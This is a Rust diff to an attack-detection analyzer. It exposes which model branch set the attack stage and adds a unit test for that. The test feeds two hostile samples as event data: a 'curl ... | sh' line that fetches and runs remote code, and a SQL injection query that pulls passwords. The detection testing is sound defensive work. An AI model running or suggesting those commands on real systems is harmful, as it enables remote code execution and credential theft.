@@ -311,14 +311,16 @@ impl ZeroDayModel {
 }
 
 #[derive(Debug, Clone)]
-struct ZeroDayScore {
-    attack_probability: f64,
-    sparse_attack_probability: f64,
-    dense_attack_probability: f64,
-    stage: String,
-    stage_probabilities: Vec<(String, f64)>,
-    matched_features: usize,
-    document_bytes: usize,
+pub struct ZeroDayScore {
+    pub attack_probability: f64,
+    pub sparse_attack_probability: f64,
+    pub dense_attack_probability: f64,
+    pub stage: String,
+    pub stage_source: &'static str,
+    pub stage_source_probability: f64,
+    pub stage_probabilities: Vec<(String, f64)>,
+    pub matched_features: usize,
+    pub document_bytes: usize,
 }
 
 /// Compact sparse weight table: one lookup returns all six class weights.
@@ -470,7 +472,8 @@ impl ZeroDayAnalyzer {
         softmax(&logs)
     }
 
-    fn evaluate_event(&self, event: &SecurityEvent) -> ZeroDayScore {
+    /// Full score with branch-level diagnostics behind the stage and verdict.
+    pub fn score_details(&self, event: &SecurityEvent) -> ZeroDayScore {
         let document = event_document(event);
         let (sparse, selected) = self.sparse_probabilities(&document);
         let dense = self.dense_probabilities(event);
@@ -483,15 +486,15 @@ impl ZeroDayAnalyzer {
         // HTTP stage labels come from the payload-aware sparse branch; other
         // event types use the structural dense branch. Detection always uses
         // the ensemble.
-        let stage_source = if matches!(
+        let (stage_source, stage_branch) = if matches!(
             event.event_type,
             EventType::HttpRequest | EventType::ApiRequest
         ) {
-            &sparse
+            ("sparse", &sparse)
         } else {
-            &dense
+            ("dense", &dense)
         };
-        let stage_index = stage_source
+        let stage_index = stage_branch
             .iter()
             .enumerate()
             .filter(|(index, _)| *index != normal)
@@ -504,6 +507,7 @@ impl ZeroDayAnalyzer {
             .get(stage_index)
             .cloned()
             .unwrap_or_else(|| "normal".to_string());
+        let stage_source_probability = stage_branch.get(stage_index).copied().unwrap_or(0.0);
         let stage_probabilities = self
             .model
             .classes
@@ -516,6 +520,8 @@ impl ZeroDayAnalyzer {
             sparse_attack_probability: sparse_attack,
             dense_attack_probability: dense_attack,
             stage,
+            stage_source,
+            stage_source_probability,
             stage_probabilities,
             matched_features: selected,
             document_bytes: document.len(),
@@ -524,7 +530,7 @@ impl ZeroDayAnalyzer {
 
     /// Returns `(attack_probability, stage, stage_probabilities, matched)`.
     pub fn score_event(&self, event: &SecurityEvent) -> (f64, String, Vec<(String, f64)>, usize) {
-        let score = self.evaluate_event(event);
+        let score = self.score_details(event);
         (
             score.attack_probability,
             score.stage,
@@ -562,7 +568,7 @@ impl RiskAnalyzer for ZeroDayAnalyzer {
         if document.is_empty() {
             return Ok(AnalyzerOutput::new(0.0, 0.0, 1.0));
         }
-        let score = self.evaluate_event(input.event);
+        let score = self.score_details(input.event);
         let positive = score.attack_probability >= self.model.threshold;
         let stage_map: serde_json::Map<String, serde_json::Value> = score
             .stage_probabilities
@@ -578,6 +584,8 @@ impl RiskAnalyzer for ZeroDayAnalyzer {
             "dense_probability_attack": score.dense_attack_probability,
             "threshold": self.model.threshold,
             "stage": score.stage,
+            "stage_source": score.stage_source,
+            "stage_source_probability": score.stage_source_probability,
             "positive": positive,
             "stage_probabilities": stage_map,
             "matched_features": score.matched_features,
@@ -1691,6 +1699,31 @@ mod tests {
             "probabilities must sum to 1: {total}"
         );
         assert!(event_document(&event).chars().count() <= MAX_DOC_CHARS);
+    }
+
+    #[test]
+    fn score_details_expose_branch_probabilities_and_stage_source() {
+        let analyzer = ZeroDayAnalyzer::from_embedded().unwrap();
+        let process = SecurityEvent::new(EventSource::Endpoint, EventType::ProcessExecution)
+            .with_feature("path", "/tmp/installer.sh")
+            .with_feature("arguments", "curl http://203.0.113.9/x | sh");
+        let process_score = analyzer.score_details(&process);
+        assert_eq!(process_score.stage_source, "dense");
+        assert!(process_score.sparse_attack_probability.is_finite());
+        assert!(process_score.dense_attack_probability.is_finite());
+        assert!(process_score.stage_source_probability.is_finite());
+        assert!(process_score.matched_features > 0);
+        assert!(process_score.document_bytes > 0);
+        assert_eq!(process_score.stage_probabilities.len(), 6);
+
+        let http = SecurityEvent::new(EventSource::Web, EventType::HttpRequest)
+            .with_feature("method", "GET")
+            .with_feature("path", "/item")
+            .with_feature("query", "id=1 union select password from users");
+        let http_score = analyzer.score_details(&http);
+        assert_eq!(http_score.stage_source, "sparse");
+        assert!(http_score.sparse_attack_probability.is_finite());
+        assert!(http_score.dense_attack_probability.is_finite());
     }
 
     #[test]
